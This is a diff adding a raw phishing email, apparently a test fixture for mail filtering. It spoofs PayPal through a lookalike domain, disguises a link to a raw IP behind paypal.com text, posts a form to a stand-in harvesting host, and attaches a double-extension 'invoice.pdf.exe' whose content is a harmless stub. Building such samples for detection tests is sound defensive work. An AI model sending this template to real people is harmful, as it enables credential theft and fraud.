@@ -1,0 +1,33 @@
+Received: from localhost (unknown [10.0.0.5]) by relay.internal with SMTP; Tue, 10 Nov 2026 08:01:00 +0000
+Received: from bulk.evil-sender.test (bulk.evil-sender.test [198.51.100.77]) by mx.example.net with ESMTP; Tue, 10 Nov 2026 08:00:00 +0000
+Authentication-Results: mx.example.net; spf=fail smtp.mailfrom=bounce@evil-sender.test; dkim=none; dmarc=fail header.from=paypa1.com
+Return-Path: <bounce@evil-sender.test>
+From: "PayPal Security" <security@paypa1.com>
+Reply-To: paypal.resolution.team@gmail.com
+To: victim@example.net
+Subject: Urgent: Verify your account within 24 hours
+Date: Tue, 10 Nov 2026 08:00:00 +0000
+Message-ID: <p1@evil-sender.test>
+MIME-Version: 1.0
+Content-Type: multipart/mixed; boundary="BOUND1"
+
+--BOUND1
+Content-Type: text/html; charset=utf-8
+Content-Transfer-Encoding: quoted-printable
+
+<html><body><p>Dear customer,</p><p>We detected unusual activity. Please verify your account within 24 hours:</p>
+<a href=3D"http://198.51.100.9/paypal/login.php?next=3Dhttp://evil-redirect.test/x">https://www.paypal.com/verify</a>
+<form action=3D"http://harvest.evil-redirect.test/post"><input name=3Du></form></body></html>
+
+--BOUND1
+Content-Type: application/octet-stream; name="invoice.pdf.exe"
+Content-Disposition: attachment; filename="invoice.pdf.exe"
+Content-Transfer-Encoding: base64
+
+TVqQAFRoaXMgcHJvZ3JhbSBjYW5ub3QgYmUgcnVuIGluIERPUyBtb2RlIChmYWtlIHRlc3QgcGF5
+bG9hZCwgaGFybWxlc3MpLgAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA
+AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA
+AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA
+AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA
+
+--BOUND1--
